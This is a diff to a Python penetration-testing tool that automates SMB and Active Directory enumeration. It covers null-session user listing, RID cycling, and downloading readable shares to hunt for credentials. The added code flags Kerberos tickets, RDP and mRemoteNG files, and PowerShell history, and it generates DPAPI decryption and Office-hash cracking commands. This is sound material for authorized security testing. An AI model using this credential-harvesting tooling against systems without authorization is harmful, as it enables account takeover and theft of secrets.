@@ -142,6 +142,7 @@ Uso:
 """
 
 import argparse
+import ast
 import atexit
 import base64
 import calendar
@@ -5754,7 +5755,45 @@ def looks_domain_joined(services, host):
     return any(_DOMAIN_RE.search(t or "") for t in blobs)
 
 
-def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
+# Fila de 'nxc smb --users' (samruser.py): nombre, fecha del último cambio de clave, BadPW y descripción.
+_NXC_SMB_USER_ROW_RE = re.compile(
+    r"^SMB\s+\S+\s+\d+\s+\S+\s+(\S.*?)\s+(?:\d{4}-\d\d-\d\d \d\d:\d\d:\d\d|<never>)\s+\d+\s+(.*?)\s*$", re.M)
+
+
+def _smb_users_findings(res, out, base):
+    """Lo que da un '--users' anónimo: usuarios a ad_users.txt y descripciones que parecen contraseña.
+    Devuelve los nombres."""
+    rows = [(n, d) for n, d in _NXC_SMB_USER_ROW_RE.findall(out or "") if not n.endswith("$")]
+    users = list(dict.fromkeys(n for n, _d in rows))
+    for name, desc in rows:
+        if desc and re.search(_SPIDER_SECRET_REGEX, desc, re.I):
+            res["findings"].append(("alta",
+                f"SMB: la descripción del usuario {name} parece una contraseña: "
+                + (desc[:150] if SHOW_SECRETS else "***")))
+    if users and base:
+        try:
+            _merge_write_ad_users(base, users)
+        except OSError as _swallowed:
+            warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
+    return users
+
+
+def _smb_rid_brute(res, nxc, ip, user, port_args=()):
+    """RID cycling; si hay cuentas cerca del tope de nxc (4000) se repite hasta 10000."""
+    head = [nxc, "smb", ip] + list(port_args) + ["-u", user, "-p", "", "--rid-brute"]
+    shown = f"{nxc} smb {ip}" + "".join(" " + a for a in port_args) + f" -u '{user}' -p '' --rid-brute"
+    rc, out = _run_capture_progressive(head, timeout=1800, stall_timeout=300)
+    _step(res, shown, rc == 0, out,
+          note="RID cycling por IPC$: recorre los RIDs para sacar nombres de usuario aunque --users esté capado (no es fuerza bruta de contraseñas)")
+    if max((int(x) for x in re.findall(r"(\d+):\s+\S+\\.+?\(SidType", out or "")), default=0) >= 3500:
+        rc2, out2 = _run_capture_progressive(head + ["10000"], timeout=1800, stall_timeout=300)
+        _step(res, f"{shown} 10000", rc2 == 0, out2, note="había RIDs cerca del tope por defecto (4000): se amplía")
+        if _nxc_has_data(out2):
+            rc, out = rc2, out2
+    return rc, out
+
+
+def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None, port_args=()):
     """Enumeración AD de SOLO LECTURA contra un DC con nxc, usando la identidad que
     haya abierto sesión (null → guest → Administrator; por defecto null, que basta
     para el RID cycling por IPC$). NO hace fuerza bruta de credenciales — solo lee
@@ -5775,10 +5814,8 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     res["findings"].append(("info", f"Domain Controller detectado → enum AD de solo lectura (identidad: {ident})"))
     # --rid-brute escala con el tamaño del dominio (más cuentas = más RIDs que probar) — mismo
     # motivo que en _creds_enum: progresivo en vez de timeout fijo.
-    rc, out = _run_capture_progressive([nxc, "smb", ip, "-u", user, "-p", "", "--rid-brute"],
-                                       timeout=1800, stall_timeout=300)
-    _step(res, f"{nxc} smb {ip} -u '{user}' -p '' --rid-brute", rc == 0, out,
-          note="RID cycling por IPC$: recorre los RIDs para sacar nombres de usuario aunque --users esté capado (no es fuerza bruta de contraseñas)")
+    pa = "".join(" " + a for a in port_args)
+    rc, out = _smb_rid_brute(res, nxc, ip, user, port_args)
     # Fuera cuentas de equipo ($): no sirven para AS-REP roast ni spraying y ensucian ad_users.txt
     # (lo consume fp_kerberos). El camino credencializado (_surface_ad_enum) ya las filtra; el
     # anónimo no lo hacía (#18).
@@ -5810,7 +5847,7 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     if _computers:
         res["findings"].append(("info", f"AD: {len(_computers)} cuenta(s) de equipo por RID cycling (mapa de hosts Windows): "
                                 + ", ".join(_computers[:15]) + (" …" if len(_computers) > 15 else "")))
-    _groups = sorted(set(re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidTypeGroup\)", out)))
+    _groups = sorted(set(re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidType(?:Group|Alias)\)", out)))
     if _groups:
         res["findings"].append(("info", f"AD: {len(_groups)} grupo(s) por RID cycling (estructura del dominio): "
                                 + ", ".join(_groups[:15]) + (" …" if len(_groups) > 15 else "")))
@@ -5826,9 +5863,14 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
                           ("--pass-pol", "política de contraseñas: longitud mínima y, sobre todo, si hay bloqueo de cuentas")):
             # --users/--computers escalan con el tamaño del dominio — ver la misma nota en
             # _creds_enum (donde se encontró el fallo en vivo): progresivo en vez de timeout fijo.
-            rc, out = _run_capture_progressive([nxc, "smb", ip, "-u", user, "-p", "", mod],
+            rc, out = _run_capture_progressive([nxc, "smb", ip] + list(port_args) + ["-u", user, "-p", "", mod],
                                                timeout=1800, stall_timeout=300)
-            _step(res, f"{nxc} smb {ip} -u '{user}' -p '' {mod}", rc == 0, out, note=note)
+            _step(res, f"{nxc} smb {ip}{pa} -u '{user}' -p '' {mod}", rc == 0, out, note=note)
+            if mod == "--users":
+                new = [u for u in _smb_users_findings(res, out, base) if u not in users]
+                if new:
+                    res["findings"].append(("alta", f"AD: {len(new)} usuario(s) más por --users anónimo: "
+                                            + ", ".join(new[:15]) + (" …" if len(new) > 15 else "")))
             if mod == "--pass-pol":
                 pol = _parse_pass_pol(out)
                 pp = _format_pass_pol_finding(pol)
@@ -5949,9 +5991,11 @@ def _interesting_files(out):
         name, attr = m.group("name").strip(), m.group("attr")
         if name in (".", "..") or "D" in attr:         # saltar . .. y directorios
             continue
+        if name.lower() == "gpt.ini":                  # uno por cada GPO en SYSVOL: solo la versión
+            continue
         if _SMB_LOOT_RE.search(name):
             rel = f"{cwd}\\{name}" if cwd else name
-            hits.append(rel[:150])
+            hits.append(rel)                           # entera: se usa para el 'get'
     return list(dict.fromkeys(hits))[:30]
 
 
@@ -5977,7 +6021,7 @@ def _smb_recurse_files(out):
         if name in (".", "..") or "D" in attr:         # saltar . .. y directorios
             continue
         rel = f"{cwd}\\{name}" if cwd else name
-        files.append((rel[:200], int(m.group("size"))))
+        files.append((rel, int(m.group("size"))))     # entera: recortada, el 'get' pide otra ruta
     return files
 
 
@@ -6023,7 +6067,8 @@ _LOOT_HIVALUE_NAME_RE = re.compile(
     r"\.netrc|\.git-credentials|\.pgpass|credentials|web\.config|applicationhost\.config|"
     r"unattend.*\.xml|autounattend\.xml|sysprep\.(?:inf|xml)|groups\.xml|"
     r"shadow|ntds\.dit|SAM|SYSTEM|\.psafe3|wp-config\.php|\.env|\.kdb|"
-    r"recentservers\.xml|sitemanager\.xml|filezilla\.xml|\.rdg|.+\.ppk)$")
+    r"recentservers\.xml|sitemanager\.xml|filezilla\.xml|\.rdg|.+\.ppk|"
+    r".+\.kirbi|krb5cc_[^\\/]*|.+\.ccache|.+\.rdp|confcons\.xml|consolehost_history\.txt)$")
 # Pista de siguiente paso por tipo de fichero de alto valor (cómo convertirlo en credencial).
 _LOOT_HIVALUE_HINT = [
     (re.compile(r"(?i)\.kdbx?$"), "KeePass: 'keepass2john fichero.kdbx > kp.hash; hashcat -m 13400 kp.hash rockyou.txt' → contraseña maestra"),
@@ -6036,6 +6081,11 @@ _LOOT_HIVALUE_HINT = [
     (re.compile(r"(?i)wp-config\.php$"), "WordPress: DB_USER/DB_PASSWORD y las AUTH keys — reúsalas contra la BD/el panel"),
     (re.compile(r"(?i)(?:recentservers|sitemanager|filezilla)\.xml$"), "FileZilla: <Pass> en Base64 (recentservers.xml/sitemanager.xml) → decodifícalo"),
     (re.compile(r"(?i)\.netrc$|\.git-credentials$|\.pgpass$"), "Credenciales en claro de login (netrc/git/postgres) — reúsalas directamente"),
+    (re.compile(r"(?i)\.kirbi$"), "Ticket Kerberos: 'impacket-ticketConverter fichero.kirbi t.ccache; export KRB5CCNAME=t.ccache' y úsalo con -k"),
+    (re.compile(r"(?i)\.ccache$|krb5cc_[^\\/]*$"), "Ticket Kerberos: 'export KRB5CCNAME=fichero; klist' y úsalo con -k"),
+    (re.compile(r"(?i)\.rdp$"), "RDP: mira usuario, dominio y 'password 51:b:' (cifrada con DPAPI)"),
+    (re.compile(r"(?i)confcons\.xml$"), "mRemoteNG: el atributo Password se descifra con mremoteng_decrypt (clave por defecto mR3m)"),
+    (re.compile(r"(?i)consolehost_history\.txt$"), "Historial de PowerShell: léelo entero, suele llevar credenciales en comandos"),
 ]
 # Shares de sistema/admin que --loot NO recorre (binarios/enormes/sin sentido de botín de texto).
 _LOOT_SKIP_SHARES = {"ADMIN$", "C$", "IPC$", "PRINT$"}
@@ -6163,7 +6213,15 @@ def _smbclient_get_batches(gets, limit=60000):
     return batches
 
 
-def _loot_eligible(files, cap):
+def _loot_top(eligible, n):
+    """Los `n` primeros, con los nombres de alto valor o de botín delante (antes mandaba el orden del listado)."""
+    if len(eligible) <= n:
+        return eligible
+    return sorted(eligible, key=lambda f: not (_LOOT_HIVALUE_NAME_RE.search(f[0])
+                                               or _SMB_LOOT_RE.search(f[0].rsplit("\\", 1)[-1])))[:n]
+
+
+def _loot_eligible(files, cap, max_files=_LOOT_MAX_FILES):
     """De (rel, size) elige lo descargable: tamaño en (0, cap], sin travesía '..', sin ';' ni
     comilla doble ni caracteres de control en el nombre (ver _smbclient_unsafe_name: romperían
     — o inyectarían comandos en — el script -c de smbclient al armar 'get "rel" "local"'; el
@@ -6184,7 +6242,9 @@ def _loot_eligible(files, cap):
             skipped_fp += 1
             continue
         eligible.append((rel, sz))
-    return eligible[:_LOOT_MAX_FILES], skipped_big, skipped_fp, skipped_quote
+    if max_files is not None:
+        eligible = _loot_top(eligible, max_files)
+    return eligible, skipped_big, skipped_fp, skipped_quote
 
 
 _LOOT_BIG_NAME_RE = re.compile(
@@ -6267,7 +6327,9 @@ def _smbclient_auth(user, secret="", is_hash=False, domain="", use_krb=False):
     krb = ([f"--realm={domain.upper()}"] if domain else []) + ["-k"] if use_krb else []
     if is_hash:
         nt = (secret or "").split(":")[-1]
-        return ["-U", f"{up}%{nt}", "--pw-nt-hash"] + krb
+        # ANTES de -U: smbclient procesa -U en el acto y, sin la marca ya puesta, el kinit usa los
+        # 32 caracteres del hash como contraseña en claro.
+        return ["--pw-nt-hash", "-U", f"{up}%{nt}"] + krb
     return ["-U", f"{up}%{secret or ''}"] + krb
 
 
@@ -6279,9 +6341,7 @@ def _loot_authfile_argv(auth):
     pasa la credencial a nxc por fichero ('-p <fichero>') en vez de en el argv. Devuelve
     (exec_argv, authfile_path_o_None); el authfile lo escribe aquí con permisos 0600 (mkstemp) y lo
     BORRA el llamante al terminar. Se dejan igual, sin fichero: la forma anónima ('-N') y la de
-    pass-the-hash ('-U user%NT --pw-nt-hash') —el authfile de smbclient solo admite
-    usuario/contraseña/dominio en claro, no un hash NT, y un hash es además menos reutilizable que
-    la contraseña—. '--realm'/'-k' (Kerberos) se conservan: '-A' convive con ellos (smbclient lee
+    pass-the-hash ('--pw-nt-hash -U user%NT'), menos reutilizable que la contraseña. '--realm'/'-k' (Kerberos) se conservan: '-A' convive con ellos (smbclient lee
     usuario/contraseña del fichero y pide su propio TGT), confirmado contra un DC de laboratorio.
     Puro salvo por el fichero temporal → testeable sin red."""
     if "--pw-nt-hash" in auth:
@@ -6306,7 +6366,61 @@ def _loot_authfile_argv(auth):
     return ["-A", path] + auth[:ui] + auth[ui + 2:], path
 
 
-def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
+# Fallo al ABRIR SESIÓN (no al entrar en un share): repetirlo con otro share solo suma logins fallidos.
+_SMB_AUTH_FAIL_RE = re.compile(r"session setup failed|Preauthentication failed|Kinit for .{1,200}? failed", re.I)
+
+
+def _loot_gap(res, cred_label, share, why, detail=""):
+    """Contenido de un share sin revisar (del todo): una línea de cobertura por credencial y motivo."""
+    miss = res.setdefault("_loot_miss", {}).setdefault((cred_label, why), {})
+    miss[share] = detail
+    who = f"cred {cred_label}" if cred_label else "sin credencial"
+    head = f"Botín SMB ({who}): contenido sin revisar del todo — {why} — en "
+    res["gaps"] = [g for g in res.get("gaps", []) if not g.startswith(head)]
+    _add_gap(res, head + ", ".join(f"'{sh}'" + (f" ({d})" if d else "") for sh, d in miss.items()))
+
+
+def _loot_gap_done(gap, reviewed):
+    """¿Es un hueco de botín cuyos shares ya se han leído enteros? (--resume con otra credencial)."""
+    if not (reviewed and str(gap).startswith("Botín SMB (") and " — en " in gap):
+        return False
+    shares = re.findall(r"'([^']+)'", gap.rsplit(" — en ", 1)[1])
+    return bool(shares) and set(shares) <= set(reviewed)
+
+
+_DPAPI_BLOB_RE = re.compile(r"(?i)(?:^|\\)Microsoft\\(?:Credentials|Vault)\\")
+_DPAPI_KEY_RE = re.compile(r"(?i)(?:^|\\)Microsoft\\Protect\\(S-1-5-21(?:-\d+)+)\\"
+                           r"[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}$")   # solo GUID: no 'Preferred', 'CREDHIST'…
+
+
+def _loot_dpapi(res, tag, share, local_map):
+    """Blob de Credentials/Vault + clave maestra de Protect descargados = una credencial a un comando."""
+    have_local = [(rel, local) for rel, local, _sz in local_map if os.path.exists(local)]
+    blobs = [(rel, local) for rel, local in have_local if _DPAPI_BLOB_RE.search(rel)]
+    keys = {}
+    for rel, local in have_local:
+        m = _DPAPI_KEY_RE.search(rel)
+        if m:
+            keys.setdefault(m.group(1), []).append(local)
+    if not (blobs and keys):
+        return
+    dpapi = _impacket_suggest_bin("dpapi")
+    creds = [(r, lo) for r, lo in blobs if "\\credentials\\" in ("\\" + r).lower()]
+    for sid, mks in keys.items():
+        f = (f"Botín{tag} '{share}': DPAPI — {len(blobs)} blob(s) de Credentials/Vault y {len(mks)} clave(s) "
+             f"maestra(s) del SID {sid}; con la contraseña de ese usuario se descifran")
+        res["findings"].append(("alta", f))
+        cmds = [f"{dpapi} masterkey -file {shlex.quote(str(mks[0]))} -sid {sid} -password 'PASS_DEL_USUARIO'"
+                "   # repite con cada clave maestra; imprime 'Decrypted key: 0x…'"]
+        if creds:
+            cmds += [f"{dpapi} credential -file {shlex.quote(str(lo))} -key 0xCLAVE_DESCIFRADA" for _r, lo in creds[:4]]
+        else:
+            cmds.append(f"{dpapi} vault -vpol FICHERO.vpol -key 0xCLAVE_DESCIFRADA   # ficheros de {share}: "
+                        f"{blobs[0][0]}")
+        _attach_cmd(res, f, cmds)
+
+
+def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None, port=None):
     """--loot: DESCARGA (SOLO LECTURA) de un share legible los ficheros bajo el cap de tamaño
     (LOOT_MAX_MB), los guarda en <base>/loot/<share>/ y hace grep LOCAL de su CONTENIDO buscando
     secretos — más a fondo que el spider por nombre o el --content de nxc, porque lee DENTRO de
@@ -6321,15 +6435,20 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
     HOSTNAME, no la IP, en el UNC para construir el SPN 'cifs/host' — con la IP como target da
     'NT_STATUS_NOT_SUPPORTED' aunque krb5.conf/reloj ya estén bien (operator-reported en vivo,
     HTB Voleur). Se usa el hostname SOLO en el UNC; '-I ip' fuerza la conexión TCP por la IP
-    (no depende de que el hostname resuelva vía DNS/hosts, solo hace falta como string para el SPN)."""
+    (no depende de que el hostname resuelva vía DNS/hosts, solo hace falta como string para el SPN).
+    Devuelve 'ok', 'parcial', 'fallo', 'auth' (no abrió sesión) o None (share que no se recorre);
+    lo que no sea 'ok' queda como hueco de cobertura."""
     if share.upper() in _LOOT_SKIP_SHARES:
-        return
+        return None
     if not have("smbclient"):
         res["missing"].append("smbclient")
-        return
+        _loot_gap(res, cred_label, share, "falta smbclient")
+        return "fallo"
     tag = f" (cred {cred_label})" if cred_label else ""
     target = smb_target if smb_target else ip
     conn = ["-I", ip] if smb_target and smb_target != ip else []
+    if port and int(port) != 445:
+        conn += ["-p", str(port)]
     # El secreto NO se pasa en el argv de smbclient: _loot_authfile_argv lo mueve a un fichero
     # temporal 0600 ('-A') cuando es contraseña en claro (ver su docstring). exec_auth es lo que se
     # EJECUTA; `auth` (con el '-U user%pass' original) se sigue usando solo para construir la línea
@@ -6355,13 +6474,23 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
         for _m in _msk:
             txt = txt.replace(_m, "***")
         return txt
-    _auth_s = _shown(' '.join(conn + auth))
+    # el ccache es un temporal que se borra: en el informe, un nombre que el operador pueda generar
+    _auth_s = re.sub(r"--use-krb5-ccache=\S+", "--use-krb5-ccache=TGT.ccache", _shown(' '.join(conn + auth)))
     _unc_s = shlex.quote(f"//{target}/{share}")   # para los pasos, que se copian desde el informe
-    rc, out = run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "recurse ON; ls"], timeout=120, **_rk)
+    rc, out = run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "recurse ON; ls"], timeout=600, **_rk)
     files = _smb_recurse_files(out)
     cap = int(LOOT_MAX_MB * 1024 * 1024)
-    eligible, skipped_big, skipped_fp, skipped_quote = _loot_eligible(files, cap)
+    eligible, skipped_big, skipped_fp, skipped_quote = _loot_eligible(files, cap, max_files=None)
+    _over = max(0, len(eligible) - _LOOT_MAX_FILES)
+    eligible = _loot_top(eligible, _LOOT_MAX_FILES)
     _partial = " — OJO: el listado se cortó por timeout, puede estar incompleto" if rc is None and files else ""
+    state = "ok"
+    if _partial:
+        state = "parcial"
+        _loot_gap(res, cred_label, share, "el listado se cortó por timeout")
+    if _over:
+        state = "parcial"
+        _loot_gap(res, cred_label, share, f"tope de {_LOOT_MAX_FILES} ficheros por share", f"{_over} sin descargar")
     # Ficheros de alto valor por encima del tope (ntds.dit, hives, .vhdx, .zip, .dmp…): no se bajan, pero
     # se LISTAN para que no desaparezcan tras un simple contador (auditoría SMB, hueco de cobertura).
     # UN hallazgo por share (no uno por fichero: un share de instaladores trae decenas de .zip): 'alta'
@@ -6379,22 +6508,26 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
             # El listado FALLÓ (logon failure, access denied, NOT_SUPPORTED con Kerberos, timeout):
             # no es "0 ficheros", es que no se pudo comprobar nada.
             _st = re.search(r"NT_STATUS_\w+", out)
+            _why = _st.group(0) if _st else "timeout o sin respuesta"
             _step(res, f"smbclient {_unc_s} {_auth_s} -c 'recurse ON; ls'   # --loot: listado FALLIDO",
                   False, out, note=f"--loot: NO se pudo listar '{share}' "
-                  f"({_st.group(0) if _st else 'timeout o sin respuesta'}) — no se comprobó nada, no significa que esté vacío")
+                  f"({_why}) — no se comprobó nada, no significa que esté vacío")
             _loot_cleanup()
-            return
+            _loot_gap(res, cred_label, share, f"no se pudo listar ({_why})")
+            return "auth" if _SMB_AUTH_FAIL_RE.search(out) else "fallo"
         _step(res, f"smbclient {_unc_s} {_auth_s} -c 'recurse ON; ls'   # --loot: nada bajo el cap",
               bool(files), out, note=f"--loot: 0 ficheros ≤ {LOOT_MAX_MB} MB en '{share}' "
               f"({len(files)} fichero(s); {skipped_big} por encima del cap; {skipped_fp} ruido de instalador; "
               f"{skipped_quote} con ';', comilla o carácter de control en el nombre — NO descargados, bájalos a mano){_partial}")
         _loot_cleanup()
-        return
+        if state == "ok":
+            res.setdefault("_loot_ok", set()).add(share)
+        return state
     # Directorio local de botín: <base>/loot/<share>/ (o un temporal si no hay --salida).
     import tempfile
     loot_root = (Path(base) / "loot" / _fs_safe(share)) if base else Path(tempfile.mkdtemp(prefix="palantir_loot_"))
     # Descarga: un smbclient con todos los 'get' (dirs locales creados antes; smbclient no los crea).
-    gets, local_map, _pre = [], [], {}
+    gets, local_map, _pre, _cut_get = [], [], {}, False
     for rel, sz in eligible:
         local = loot_root / rel.replace("\\", "/")
         try:
@@ -6408,8 +6541,15 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
         gets.append(f'get "{rel}" "{local}"')
         local_map.append((rel, local, sz))
     for _batch in _smbclient_get_batches(gets):
-        run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "prompt OFF; " + "; ".join(_batch)], timeout=600, **_rk)
+        _grc, _ = run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "prompt OFF; " + "; ".join(_batch)], timeout=600, **_rk)
+        _cut_get = _cut_get or _grc is None
     _loot_cleanup()   # ya no hacen falta más conexiones smbclient: borra el authfile temporal
+    # os.path.exists (no Path): un nombre demasiado largo para el disco local no debe lanzar
+    _failed = len(eligible) - sum(1 for _r, _l, _s in local_map if os.path.exists(_l))
+    if _failed or _cut_get:
+        state = "parcial"
+        _loot_gap(res, cred_label, share, "descarga cortada por timeout" if _cut_get else "descargas fallidas",
+                  f"{_failed} fichero(s) sin descargar" if _failed else "")
     # Grep LOCAL de lo descargado (+ marca por nombre los binarios de alto valor).
     # El VALOR del secreto va en el TEXTO del hallazgo (lo que el operador quiere leer); al bloque
     # de comandos solo van recetas REALES de cracking (vault/clave/GPP). La evidencia línea-a-línea
@@ -6430,6 +6570,16 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
         is_hivalue = bool(_LOOT_HIVALUE_NAME_RE.search(rel))
         local_rel = f"loot/{_fs_safe(share)}/" + rel.replace("\\", "/")
         _u16 = _loot_decode_utf16(data)
+        # Office cifrado: contenedor OLE con un flujo 'EncryptedPackage' (el nombre va en UTF-16)
+        if data.startswith(b"\xd0\xcf\x11\xe0") and "EncryptedPackage".encode("utf-16-le") in data:
+            with_hits += 1
+            _of = f"Botín{tag} '{share}': {rel} — documento Office cifrado con contraseña"[:400]
+            res["findings"].append(("alta", _of))
+            _attach_cmd(res, _of, [
+                f"office2john {shlex.quote(str(local))} > office.hash   # quita el 'fichero:' inicial del hash",
+                "hashcat -m 9600 office.hash /usr/share/wordlists/rockyou.txt   # 9600=Office 2013+, 9500=2010, 9400=2007"])
+            evidence.append(f"{local_rel}  (Office cifrado)")
+            continue
         if _u16 is None and _is_probably_binary(data[:4096]):
             if is_hivalue:                              # binario de oro (.kdbx/.pfx/…): grep no lo ve → márcalo por nombre
                 with_hits += 1
@@ -6466,7 +6616,36 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None):
           note=f"--loot: {looted} fichero(s) ≤ {LOOT_MAX_MB} MB descargados de '{share}' a {loot_root} "
                f"({with_hits} con coincidencia; {skipped_big} por encima del cap; {skipped_fp} ruido de instalador; "
                f"{skipped_quote} con ';', comilla o carácter de control en el nombre — NO descargados, bájalos a mano"
-               f"; {_stale} ya estaban en disco sin que esta identidad los reescribiera){_partial}")
+               f"; {_stale} ya estaban en disco sin que esta identidad los reescribiera"
+               + (f"; {_failed} NO se pudieron descargar" if _failed else "")
+               + (f"; {_over} más sin descargar por el tope de {_LOOT_MAX_FILES}" if _over else "")
+               + f"){_partial}")
+    _loot_dpapi(res, tag, share, local_map)
+    if state == "ok":
+        res.setdefault("_loot_ok", set()).add(share)
+    return state
+
+
+def _loot_shares(res, ip, shares, auth_of, base, cred_label="", smb_target=None, port=None):
+    """Botín de varios shares. Devuelve los que NO quedaron revisados del todo. Si una identidad no
+    abre sesión, no se repite con sus otros shares (cada intento suma un login fallido a la cuenta).
+    NETLOGON es SYSVOL\\<dominio>\\scripts: si SYSVOL se leyó entero no se baja dos veces."""
+    pending, dead, sysvol_ok = [], [], False
+    for share in sorted(shares, key=lambda sh: sh.upper() != "SYSVOL"):
+        auth = auth_of(share)
+        if share.upper() == "NETLOGON" and sysvol_ok:
+            continue
+        if auth in dead:
+            _loot_gap(res, cred_label, share, "no intentado: smbclient no abrió sesión con esta identidad")
+            pending.append(share)
+            continue
+        state = _loot_share(res, ip, share, auth, base, cred_label=cred_label, smb_target=smb_target, port=port)
+        if state == "auth":
+            dead.append(auth)
+        if state not in ("ok", None):
+            pending.append(share)
+        sysvol_ok = sysvol_ok or (share.upper() == "SYSVOL" and state == "ok")
+    return pending
 
 
 def _fs_safe(name):
@@ -6475,15 +6654,20 @@ def _fs_safe(name):
     return safe if safe.strip(".") else "share"      # '.'/'..' se saldrían de loot/
 
 
-def _smb_spider(res, ip, share, user):
+def _smb_spider(res, ip, share, user, port=None):
     """Lista recursivamente (SOLO LECTURA) un share legible con smbclient y marca los
-    ficheros interesantes como hallazgos."""
+    ficheros interesantes como hallazgos. Devuelve False si no se pudo listar."""
     auth = ["-N"] if user == "" else ["-U", f"{user}%"]
+    if port:
+        auth = ["-p", str(port)] + auth
     cmd = ["smbclient", f"//{ip}/{share}"] + auth + ["-c", "recurse ON; ls"]
     rc, out = run_capture(cmd, timeout=60)
     _step(res, shlex.join(cmd), rc == 0, out,
           note=f"listar en recursivo el share '{share}' (solo lectura) para localizar ficheros jugosos")
+    listed = rc == 0 or bool(_smb_recurse_files(out))
     auth_s = "-N" if user == "" else f"-U {shlex.quote(user + '%')}"
+    if port:
+        auth_s = f"-p {port} {auth_s}"
     unc = shlex.quote(f"//{ip}/{share}")          # hay shares con espacios ('Department Shares')
     for f in _interesting_files(out):
         _smbf_f = f"SMB '{share}': fichero interesante — {f}"
@@ -6501,6 +6685,7 @@ def _smb_spider(res, ip, share, user):
             _smbf_cmd = f"smbclient {unc} {auth_s} -c {shlex.quote(inner)}   # descargar"
         res["next"].append(_smbf_cmd)
         _attach_cmd(res, _smbf_f, [_smbf_cmd])
+    return listed
 
 
 # Regex de secretos para el spidering de CONTENIDO (nxc --spider --content), cuando no se
@@ -6565,7 +6750,7 @@ def _spider_hit_relpath(unc, share):
 _SPIDER_FP_PATH_RE = re.compile(
     r"dd_vcredist|dd_depcheck|dd_dotnet|vcredist|vc_redist|aspnetsetup|"
     r"CBS\.log|DISM\.log|setupact\.log|setupapi|WindowsUpdate\.log|ngen\.log|gacutil|"
-    r"/Temp/MSI[0-9A-Fa-f]{3,}\.(?:txt|log)", re.I)
+    r"[\\/]Temp[\\/]MSI[0-9A-Fa-f]{3,}\.(?:txt|log)", re.I)
 
 
 def _split_spider_hits(hits):
@@ -6635,12 +6820,65 @@ def _is_samba(ports):
     return any("samba" in (p.get("product", "") or "").lower() for p in ports)
 
 
+def _smb_module_ran(rc, out, session=True):
+    """¿Vale como 'no' el silencio de un módulo de nxc? Cortado, nunca. Con `session` hace falta '[+]'
+    (con credencial nxc no corre módulos sin login; con la nula sí, pero los que van por el recurso IPC
+    fallan callados); sin ella basta el banner: el módulo abre su propia conexión."""
+    return rc is not None and ("[+]" if session else "[*]") in (out or "")
+
+
+def _note_unreviewed(res, read_findings, pending):
+    """Añade al hallazgo de «share legible» qué shares quedaron sin revisar."""
+    for text, names in read_findings:
+        left = [n for n in names if n in pending]
+        if not left:
+            continue
+        new = f"{text} (contenido sin revisar del todo: {', '.join(left)})"
+        res["findings"] = [(sv, new if t == text else t) for sv, t in res["findings"]]
+        if text in res.get("_cmd_for", {}):
+            res["_cmd_for"][new] = res["_cmd_for"].pop(text)
+
+
+def _drop_spider_dups(res, loot):
+    """Un fichero que el botín ya reporta (con su contenido) no se repite como «fichero interesante»."""
+    told = [t for _s, t in loot["findings"]]
+    for sev, text in list(res["findings"]):
+        m = re.match(r"^SMB '(.+?)': fichero interesante — (.+)$", text)
+        if m and any(f"'{m.group(1)}': {m.group(2)} — " in t for t in told):
+            res["findings"].remove((sev, text))
+            for cmd in res.get("_cmd_for", {}).pop(text, []):
+                if cmd in res["next"]:
+                    res["next"].remove(cmd)
+
+
+def _smb_local_enum(res, nxc, ip, base, port_args=()):
+    """Sesión nula en un equipo que no es DC: cuentas LOCALES por SAMR (solo lectura)."""
+    pa = "".join(" " + a for a in port_args)
+    rc, out = _run_capture_progressive([nxc, "smb", ip] + list(port_args) + ["-u", "", "-p", "", "--users"],
+                                       timeout=1800, stall_timeout=300)
+    _step(res, f"{nxc} smb {ip}{pa} -u '' -p '' --users", rc == 0, out, note="cuentas locales por sesión nula (SAMR)")
+    users = _smb_users_findings(res, out, base)
+    rc, rid = _smb_rid_brute(res, nxc, ip, "", port_args)
+    users += [u for u in re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidTypeUser\)", rid or "") if not u.endswith("$")]
+    users = list(dict.fromkeys(users))
+    if users:
+        res["findings"].append(("alta", f"SAM: {len(users)} cuentas locales por sesión nula: "
+                                + ", ".join(users[:15]) + (" …" if len(users) > 15 else "")))
+
+
 def fp_smb(ip, ports, services, host, deep, base=None):
     res = _fp("smb", "SMB / RPC", [p["port"] for p in ports])
     nxc = nxc_bin()   # se necesita ya aquí: decide si el fallback de rpcclient (abajo) hace falta
+    # Sin 445 (equipo viejo/Samba solo con 139, u otro puerto) las órdenes sin puerto van a uno cerrado.
+    _pn = {p["port"] for p in ports}
+    sport = None if not _pn or 445 in _pn else (139 if 139 in _pn else min(_pn))
+    pargs = ["--port", str(sport)] if sport else []          # nxc
+    pa = f" --port {sport}" if sport else ""
+    pc = ["-p", str(sport)] if sport else []                  # smbclient / rpcclient
+    pcs = f" -p {sport}" if sport else ""
     if have("smbclient"):
-        rc, out = run_capture(["smbclient", "-N", "-L", f"//{ip}"], timeout=40)
-        _step(res, f"smbclient -N -L //{ip}", rc == 0, out,
+        rc, out = run_capture(["smbclient", "-N", "-L", f"//{ip}"] + pc, timeout=40)
+        _step(res, f"smbclient -N -L //{ip}{pcs}", rc == 0, out,
               note="listar comparticiones SIN credenciales (sesión nula): muchos servidores lo permiten")
         for line in out.splitlines():
             # El nombre puede llevar espacios ('Department Shares  Disk'): se toma hasta la 1ª columna
@@ -6648,7 +6886,8 @@ def fp_smb(ip, ports, services, host, deep, base=None):
